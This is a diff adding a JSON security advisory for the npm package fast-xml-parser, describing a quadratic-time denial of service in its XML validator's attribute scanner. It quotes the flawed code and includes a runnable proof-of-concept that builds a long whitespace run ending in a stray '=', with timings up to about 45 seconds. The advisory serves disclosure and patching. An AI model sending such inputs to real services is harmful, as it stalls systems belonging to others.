@@ -1,0 +1,59 @@
+{
+  "Severity": "MODERATE",
+  "UpdatedAt": "2026-12-01T23:35:25Z",
+  "Package": {
+    "Ecosystem": "NPM",
+    "Name": "fast-xml-parser"
+  },
+  "Advisory": {
+    "DatabaseId": 545243,
+    "Id": "GSA_kwCzR0hTQS03Y2Z3LXcycmYtZjNqY84ACFHb",
+    "GhsaId": "GHSA-7cfw-w2rf-f3jc",
+    "References": [
+      {
+        "Url": "https://github.com/NaturalIntelligence/fast-xml-parser/security/advisories/GHSA-7cfw-w2rf-f3jc"
+      },
+      {
+        "Url": "https://nvd.nist.gov/vuln/detail/CVE-2026-141469"
+      },
+      {
+        "Url": "https://github.com/NaturalIntelligence/fast-xml-parser/commit/4a1623bc23c011fd5ea0b72c21b00f3109688e6c"
+      },
+      {
+        "Url": "https://github.com/NaturalIntelligence/fast-xml-parser/releases/tag/v5.12.1"
+      },
+      {
+        "Url": "https://github.com/advisories/GHSA-7cfw-w2rf-f3jc"
+      }
+    ],
+    "Identifiers": [
+      {
+        "Type": "GHSA",
+        "Value": "GHSA-7cfw-w2rf-f3jc"
+      },
+      {
+        "Type": "CVE",
+        "Value": "CVE-2026-141469"
+      }
+    ],
+    "Description": "### Summary\n\nReported by Nikhil Agrawal, Mettle Labs; reproduced only against a clean local install of `fast-xml-parser@5.11.2` on their own machine. `scanAttributeTokens` in `src/validator.js` rescans a leading-whitespace run on every loop iteration when it hits a stray `=`, giving Theta(n^2) time. A few-hundred-KB input stalls the event loop for tens of seconds. Reachable on the default path via both `XMLValidator.validate(xml)` and `new XMLParser().parse(xml, true)`, no non-default options.\n\n### Details\n\n\n`src/validator.js`, `scanAttributeTokens` — on a `=` with no attribute name before it, `i` is reset to one past the **token start**, not past the `=`, so the leading-whitespace scan repeats:\n\n```js\nfunction scanAttributeTokens(attrStr) {\n  const tokens = [];\n  const len = attrStr.length;\n  let i = 0;\n  while (i \u003c len) {\n    const tokenStart = i;\n    // Leading whitespace before the name.\n    while (i \u003c len \u0026\u0026 isWhiteSpace(attrStr[i])) i++;\n    if (i \u003e= len) break;\n    if (attrStr[i] === '=') {\n      // No name before this '=' — not a valid attribute start.\n      i = tokenStart + 1;      // \u003c-- rewinds to tokenStart+1, NOT past the '=' -\u003e re-scans the whitespace\n      continue;\n    }\n    ...\n```\n\nFor an attribute string of the shape `\u003cwhitespace run\u003e =`, each outer iteration advances `tokenStart` by one but re-walks the entire remaining whitespace run up to the `=`, so total work is quadratic in the run length. It is reached whenever an element's attribute section is scanned, which both `XMLValidator.validate()` and `XMLParser.parse(xml, true)` (validation enabled) do on the default path. (This scanner is a recent regex -\u003e hand-scanner rewrite; the quadratic rescan is in the rewrite.)\n\n### Proof of concept\n\n\nA few-hundred-KB document hangs the validator. Runnable against a clean `npm i fast-xml-parser@5.11.2`\n(Node \u003e= 18):\n\n```js\n// poc-fxp-quadratic.mjs\nimport { XMLValidator, XMLParser } from \"fast-xml-parser\";\n\nfor (const n of [20000, 40000, 80000, 160000]) {\n  const xml = \"\u003ca \" + \" \".repeat(n) + \"=\u003e\";          // \u003celement\u003e\u003cwhitespace run\u003e=  -\u003e stray '='\n  const t0 = process.hrtime.bigint();\n  XMLValidator.validate(xml);                          // path 1: validate()\n  const ms = Number(process.hrtime.bigint() - t0) / 1e6;\n  console.log(`validate   n=${n}  ${ms.toFixed(0)} ms`);\n}\n\n// path 2: XMLParser.parse(xml, true) hits the same scanner\nconst big = \"\u003ca \" + \" \".repeat(200000) + \"=\u003e\";\nconst t0 = process.hrtime.bigint();\ntry { new XMLParser().parse(big, true); } catch (_) {}\nconsole.log(`parse(.,true) n=200000  ${(Number(process.hrtime.bigint() - t0) / 1e6).toFixed(0)} ms`);\n```\n\nMeasured on `fast-xml-parser@5.11.2` (unpatched): n=20k -\u003e 461 ms, 40k -\u003e 1755 ms, 80k -\u003e 7108 ms, 160k -\u003e 29847 ms (~4x per 2x length = quadratic); **200k -\u003e ~45 s**. A ~200 KB request stalls the event loop ~45 s.\n\n### Impact\n\n\nA single few-hundred-KB document sent to any service that validates or parses (with validation) attacker-controlled XML via fast xml-parser stalls the Node event loop for tens of seconds — a remote denial of service on the most-installed XML parser for Node, on the default code path.",
+    "Origin": "UNSPECIFIED",
+    "PublishedAt": "2026-12-01T23:35:22Z",
+    "Severity": "MODERATE",
+    "Summary": "fast-xml-parser: Quadratic-time (ReDoS-class) denial of service in XMLValidator attribute scanner, default options",
+    "UpdatedAt": "2026-12-01T23:35:25Z",
+    "WithdrawnAt": "",
+    "CVSS": {
+      "Score": 5.3,
+      "VectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L"
+    }
+  },
+  "Versions": [
+    {
+      "FirstPatchedVersion": {
+        "Identifier": "5.12.1"
+      },
+      "VulnerableVersionRange": "\u003c= 5.12.0"
+    }
+  ]
+}
